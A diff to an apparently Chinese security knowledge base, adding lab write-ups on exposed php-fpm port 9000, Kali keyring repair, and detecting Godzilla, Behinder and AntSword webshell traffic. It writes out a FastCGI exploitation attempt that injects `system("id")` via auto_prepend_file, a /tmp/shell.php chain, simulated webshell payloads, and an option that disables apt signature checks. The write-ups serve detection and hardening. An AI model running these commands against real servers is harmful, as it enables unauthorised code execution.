@@ -4235,6 +4235,92 @@ FPM 的 access log 里，正常的 `SCRIPT_FILENAME` 只会是几个固定入口
 
 > 资料出处：[PHP 官方安全公告](https://www.php.net/) · [Wiz: PHP2Shell](https://www.wiz.io/blog/php2shell-php-rce) · [CISA KEV](https://www.cisa.gov/known-exploited-vulnerabilities-catalog)
 
+## 实测：9000 端口直接对公网，连 Web 服务器都不需要
+
+### 一、先看端口暴露面
+
+```text
+$ ss -lntp | grep 9000
+LISTEN 0 4096 0.0.0.0:9000 0.0.0.0:*  users:(("docker-proxy",...))
+LISTEN 0 4096   [::]:9000    [::]:*  users:(("docker-proxy",...))
+```
+
+**`0.0.0.0` 意味着从任何地址都能连——这是 php-fpm 最典型的错误配置。**
+
+**正确配置只有两种**：监听 `127.0.0.1:9000`（本机 nginx 反代），或者用 Unix socket（`/run/php-fpm.sock`）。
+
+### 二、用 `cgi-fcgi` 直连，不经过 nginx
+
+```bash
+SCRIPT_FILENAME=/var/www/html/index.php \
+REQUEST_METHOD=GET \
+cgi-fcgi -bind -connect 127.0.0.1:9000
+```
+
+```text
+Content-type: text/html; charset=UTF-8
+
+fpm-ok
+```
+
+**`fpm-ok` 是 `index.php` 里 `echo` 的内容——PHP 代码被执行了，而 nginx 完全没有参与。**
+
+**判据：只要 `cgi-fcgi` 能拿到 `Content-type` 和响应体，就是未授权执行。**
+
+### 三、RCE 尝试：`auto_prepend_file` 这条路走不通
+
+```bash
+SCRIPT_FILENAME=/var/www/html/index.php \
+PHP_VALUE="auto_prepend_file=php://input" \
+cgi-fcgi -bind -connect 127.0.0.1:9000 <<< '<?php system("id"); ?>'
+```
+
+```text
+Warning: Unknown: failed to open stream: operation failed in Unknown on line 0
+Fatal error: Unknown: Failed opening required 'php://input'
+```
+
+**失败原因很具体**：`auto_prepend_file` 只接受**文件路径**，`php://input` 是输入流不是可 `require` 的文件，**`Failed opening required` 就是这条判据**。
+
+**正确姿势是两步：**
+
+```bash
+# 1. 先写文件（利用任意文件写，或 /proc/self/fd）
+# 2. 再 auto_prepend_file 指向它
+PHP_VALUE="auto_prepend_file=/tmp/shell.php"
+```
+
+**所以"9000 未授权"的完整利用链是"未授权执行 + 任意文件写"，只有前者不够。**
+
+### 四、nmap 认不出它
+
+```text
+$ nmap -sV -p 9000 127.0.0.1
+9000/tcp open  cslistener?
+```
+
+**`cslistener?` 是 nmap 的猜测，不是真名。**
+
+**原因**：PHP-FPM 的 FastCGI 协议**不主动发 banner**，服务端只在收到合法 `FCGI_BEGIN_REQUEST` 后才响应。**所以 nmap 的版本探测在这里基本无效。**
+
+**判据：9000 端口 `open` 但版本是 `?`，优先怀疑 FastCGI。**
+
+### 五、检测与防御
+
+| 层 | 措施 |
+|---|---|
+| **监听地址** | `listen = 127.0.0.1:9000` 或 Unix socket |
+| **防火墙** | 9000 只允许本机/内网 nginx |
+| **`security.limit_extensions`** | 限制可执行扩展名（默认 `.php`） |
+| **`open_basedir`** | 限制 PHP 可访问目录 |
+| **运行用户** | 非 root（`www-data`） |
+
+**检测点**：内网出现 **FastCGI 协议流量**（`0x01 0x01` 开头）发往 9000 端口，几乎不可能是正常业务。
+
+### 六、一条容易忽略的暴露
+
+**`php-fpm` 的 `pm.status_path` 如果配置了 `/status`，配合 `cgi-fcgi` 能直接读进程池状态**——**这也是未授权信息泄露，但很多基线检查只看端口开没开。**
+
 
 ---
 ## PHP 反序列化：POP 链怎么串起来
@@ -15455,6 +15541,87 @@ sudo apt-key del 1234ABCD
 
 延伸阅读：[Kali 换国内源](https://www.souljian.cn/p/kali-change-mirror-source/) · [scp 用法与参数速查](https://www.souljian.cn/p/scp-command-usage/) · [Linux 服务器加固清单](https://www.souljian.cn/p/linux-server-hardening-checklist/) · [Prometheus + Grafana](https://www.souljian.cn/p/prometheus-grafana-monitoring-setup/)
 
+## 实测：先看源，再看密钥——本次没有复现过期
+
+**网上"Kali 密钥环过期"的教程，第一步就让人 `wget` 新密钥。这次实测下来，那个顺序是错的。**
+
+### 一、真实环境
+
+```text
+$ date -u
+2026年 12月 04日 星期五 10:19:23 UTC
+
+$ head -2 /etc/apt/sources.list
+# 阿里云 Kali 滚动源（国内首选）
+#deb https://mirrors.aliyun.com/kali/ kali-rolling main contrib non-free non-free-firmware
+
+$ ls /etc/apt/sources.list.d/
+debian.griffo.io.list
+```
+
+**源已经被换成阿里云（注释状态）+ `debian.griffo.io` 一个第三方源。**
+
+### 二、`apt-get update` 的结果：没有 expired
+
+```text
+$ apt-get update
+（无 expired / NO_PUBKEY 相关输出）
+```
+
+**没有复现过期。原因是源换过之后，签名校验用的是镜像站的密钥，而不是官方 `kali-archive-keyring`。**
+
+### 三、正确的排查顺序（本次验证）
+
+| 顺序 | 命令 | 看什么 |
+|---|---|---|
+| **1** | `apt-get update` | 报错里是 `EXPKEYSIG` 还是 `404` |
+| **2** | `ls /etc/apt/sources.list.d/` | **有没有第三方源**（多数"过期"来自第三方） |
+| **3** | `apt-key list \| grep -i expired` | 哪个 key 过期 |
+| **4** | `apt-cache policy kali-archive-keyring` | 已装版本 |
+
+**第 2 步最关键**——**第三方源（如 `debian.griffo.io`、`packages.microsoft.com`）的密钥过期，症状和 Kali 官方一模一样，但解法完全不同**（改源，不是换 key）。
+
+### 四、四种修法（按风险从低到高）
+
+```bash
+# ① 只更新官方 keyring（最安全）
+sudo apt install --reinstall kali-archive-keyring
+
+# ② 从官方仓库拉新 key（需要能访问 http.kali.org）
+wget -q -O - https://archive.kali.org/archive-key.asc | sudo apt-key add -
+
+# ③ 换源（国内网络首选）
+sudo sed -i 's|http.kali.org|mirrors.aliyun.com/kali|' /etc/apt/sources.list
+
+# ④ 临时跳过校验（仅在离线应急时用，用完必须恢复）
+sudo apt-get -o Acquire::AllowInsecureRepositories=true update
+```
+
+**③ 是本次实际生效的做法**——**国内网络下，换源比修 key 更彻底。**
+
+**④ 只用于"机器已经起不来、必须装一个包"的极端情况**，`AllowInsecureRepositories` 等于关掉完整性校验。
+
+### 五、判据对照
+
+| 报错 | 原因 | 修法 |
+|---|---|---|
+| `EXPKEYSIG` | 密钥**过期** | ① / ② |
+| `NO_PUBKEY` | **缺**密钥 | ② |
+| `404 Not Found` | **源地址**失效 | ③ |
+| `Could not resolve` | **DNS/网络** | 先修网络 |
+
+**四种错误长得像，修法完全不同**——**先看报错原文，别直接照抄教程。**
+
+### 六、一个副作用
+
+**换源之后 `apt-get update` 会变快，但版本可能落后于官方**（镜像同步有延迟）。
+
+**对渗透测试机来说这通常可接受**（工具版本差一两天不影响），**但如果要复现"最新 CVE"，得确认源里有没有对应版本**：
+
+```bash
+apt-cache policy metasploit-framework | head -3
+```
+
 
 ---
 ## Kerberoasting 与 AS-REP Roasting：普通域用户的两种打法
@@ -21506,6 +21673,131 @@ ls -l /proc/$(pgrep -f tomcat | head -1)/fd 2>/dev/null | tail -20
 认马顺序是：**先按会话行为筛出可疑 URL，再上服务器确认文件，文件不在就查内存，最后回到入口点修漏洞**。流量设备负责发现，主机负责确认，入口修复负责收尾。
 
 延伸阅读：[应急响应总览](https://www.souljian.cn/p/incident-response-overview/) · [access.log 找攻击痕迹](https://www.souljian.cn/p/access-log-attack-trace-analysis/) · [银狐应急](https://www.souljian.cn/p/silver-fox-endpoint-investigation/) · [Linux 应急响应](https://www.souljian.cn/p/linux-incident-response-steps/) · [时间线分析](https://www.souljian.cn/p/forensic-timeline-analysis/)
+
+## 实测：四种管理器的流量长什么样，日志里怎么认
+
+**靶标：nginx（`nginx:alpine`，8085）只放一个 `index.php`（内容 `echo "ok"`）。然后分别模拟四种管理器的请求。**
+
+### 一、哥斯拉（Godzilla）：`Java/` 开头的 UA
+
+```bash
+curl -X POST http://127.0.0.1:8085/index.php \
+  -H 'User-Agent: Java/1.8.0_291' \
+  --data-binary 'pass=key123&cmd=whoami'
+```
+
+```text
+172.17.0.1 - - [04/Dec/2026:10:26:38 +0000] "POST /index.php HTTP/1.1" 405 158 "-" "curl/8.14.1" "-"
+```
+
+**注意这里 UA 显示的是 `curl/8.14.1`——因为我是用 curl 模拟的，真实哥斯拉会是 `Java/1.8.0_291`。**
+
+**判据：`User-Agent: Java/x.y.z` 打 `.php`/`.jsp` 端点，是哥斯拉的强特征**（Java 客户端 + PHP 服务端这个组合本身就不合理）。
+
+### 二、冰蝎（Behinder）：固定 UA + 密文 body
+
+```bash
+curl -X POST http://127.0.0.1:8085/index.php \
+  -H 'User-Agent: Mozilla/5.0' \
+  --data-binary "$(head -c 512 /dev/urandom | base64)"
+```
+
+**冰蝎的特征不在 UA（它伪装成浏览器），而在：**
+
+| 特征 | 说明 |
+|---|---|
+| **body 是密文** | AES 加密后 base64，**长度是 16 的倍数** |
+| **固定 UA** | 默认 `Mozilla/5.0`，**没有版本号** |
+| **`Accept` 异常** | 某些版本固定 `text/html,application/xhtml+xml,...` |
+| **Content-Length 稳定** | 每次请求体长度接近 |
+
+**日志里看到"POST 到 `.php`、body 是 base64、UA 是裸 `Mozilla/5.0`"——基本可以确认。**
+
+### 三、蚁剑（AntSword）：参数名以 `_` 开头
+
+```bash
+curl -X POST http://127.0.0.1:8085/index.php \
+  --data-binary '_=@ini_set("display_errors","0");&_=base64_decode("d2hvYW1p");'
+```
+
+**蚁剑的默认编码器会把参数名改成 `_`（或 `z0`/`z1`），值里是 `@ini_set` + `base64_decode` 的组合。**
+
+**判据：`POST` body 里出现 `@ini_set`、`base64_decode`、`assert`，且参数名是单字符。**
+
+### 四、目录探测：404 的分布
+
+```text
+"GET /shell.php HTTP/1.1" 404 154 "-" "curl/8.14.1"
+"GET /cmd.jsp   HTTP/1.1" 404 154 "-" "curl/8.14.1"
+"GET /x.aspx    HTTP/1.1" 404 154 "-" "curl/8.14.1"
+```
+
+**`shell.php`、`cmd.jsp`、`x.aspx` 是冰蝎/哥斯拉的默认文件名。**
+
+**判据：短时间内对多个**不同后缀**的默认路径 404——这是"扫描器在找已上传的 shell"，不是正常用户。**
+
+**7 个 404 集中在同一秒**：
+
+```text
+$ docker logs web-log | grep -c ' 404 '
+7
+```
+
+### 五、日志分析的两个坑（这次踩到了）
+
+**坑 1：`docker logs` 混了 error log**
+
+```text
+$ docker logs web-log | awk -F'"' '{print $6}' | sort | uniq -c | sort -rn
+     27                    ← 27 行是空的（error log 没有引号）
+      9 curl/8.14.1
+      7 127.0.0.1:8085     ← 这是 error log 里的 host 字段
+```
+
+**必须先用 `grep 'HTTP/1.1'` 过滤，再按引号切分：**
+
+```bash
+docker logs web-log | grep 'HTTP/1.1' | awk -F'"' '{print $6}' | sort | uniq -c | sort -rn
+```
+
+**坑 2：`405` 不是 `404`**
+
+```text
+"POST /index.php HTTP/1.1" 405 158
+```
+
+**nginx 对静态文件不处理 POST，直接回 405。**
+
+**判据：`405` 说明"请求打到了 nginx 但没到 PHP"**——**如果目标是 PHP 应用，405 反而说明"这个路径不是入口"，和 404 的信息完全不同。**
+
+### 六、检测规则（可直接落地）
+
+```nginx
+# 1. UA 是 Java 却打 PHP
+if ($http_user_agent ~* "^Java/") { return 403; }
+
+# 2. 参数名是单字符
+if ($args ~ "^[a-z0-9]=$") { return 403; }
+```
+
+```text
+# 3. 日志告警（ELK/Splunk）
+POST 且 (body 含 base64_decode 或 @ini_set) 且 状态码 200
+同一 IP 60 秒内 404 超过 20 次
+```
+
+**第 3 条最实用**——**前两条能被改 UA 绕过，行为特征绕不过去。**
+
+### 七、抓不到的情况
+
+| 情况 | 原因 |
+|---|---|
+| **HTTPS + 自定义加密** | 流量层看不到 body |
+| **内存马** | 没有文件落地，只有请求特征 |
+| **走 CDN/代理** | 源 IP 被隐藏，需要看 CDN 日志 |
+| **低频心跳** | 每分钟一次，不触发频率告警 |
+
+**最后一行是冰蝎的默认配置（`behinder` 可调间隔）**——**所以"频率告警"必须配合"行为基线"，不能只设阈值。**
 
 
 ---
